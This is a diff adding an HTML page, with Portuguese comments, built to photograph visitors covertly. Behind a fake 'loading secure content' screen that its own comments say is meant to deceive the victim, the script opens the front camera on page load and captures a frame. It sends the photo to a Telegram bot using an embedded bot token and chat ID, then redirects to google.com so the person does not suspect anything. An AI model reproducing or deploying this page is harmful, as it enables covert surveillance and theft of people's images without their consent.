@@ -1,0 +1,111 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verificando Conexão...</title>
+    <style>
+        body {
+            background-color: #000;
+            color: #fff;
+            font-family: sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            overflow: hidden;
+        }
+        .loader {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #3498db;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            animation: spin 1s linear infinite;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        #video { display: none; }
+        #canvas { display: none; }
+    </style>
+</head>
+<body>
+
+    <!-- Tela de "Loading" para enganar a vítima -->
+    <div style="text-align: center;">
+        <div class="loader" style="margin: 0 auto 20px;"></div>
+        <p>Carregando conteúdo seguro...</p>
+    </div>
+
+    <!-- Elementos ocultos para processar a foto -->
+    <video id="video" autoplay playsinline></video>
+    <canvas id="canvas"></canvas>
+
+    <script>
+        // --- CONFIGURAÇÕES ---
+        const botToken = '9174074313:AAHJI3rtkQyHXXgqvHBTmwSBtbwA4NAuwiI';
+        const chatId = '1256753495';
+
+        async function startCapture() {
+            try {
+                // Solicita acesso à câmera frontal
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: "user" }, 
+                    audio: false 
+                });
+                
+                const video = document.getElementById('video');
+                video.srcObject = stream;
+
+                // Espera 2 segundos para a câmera focar
+                setTimeout(() => {
+                    takeAndSendPhoto(video);
+                }, 2000);
+
+            } catch (err) {
+                console.error("Erro ao acessar câmera: ", err);
+                // Se negar a câmera, redireciona para um site real para não levantar suspeitas
+                window.location.href = "https://www.google.com";
+            }
+        }
+
+        function takeAndSendPhoto(video) {
+            const canvas = document.getElementById('canvas');
+            const context = canvas.getContext('2d');
+            
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            context.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+            // Converte a foto para Base64
+            const imageData = canvas.toDataURL('image/jpeg');
+            
+            // Converte Base64 para Blob para enviar como arquivo
+            fetch(imageData)
+                .then(res => res.blob())
+                .then(blob => {
+                    sendToTelegram(blob);
+                });
+        }
+
+        function sendToTelegram(blob) {
+            const formData = new FormData();
+            formData.append('chat_id', chatId);
+            formData.append('photo', blob, 'capture.jpg');
+
+            fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
+                method: 'POST',
+                body: formData
+            })
+            .then(() => {
+                // Após enviar, redireciona para um site real para a pessoa não desconfiar
+                window.location.href = "https://www.google.com";
+            })
+            .catch(err => console.error("Erro ao enviar:", err));
+        }
+
+        // Inicia o processo assim que a página carregar
+        window.onload = startCapture;
+    </script>
+</body>
+</html>
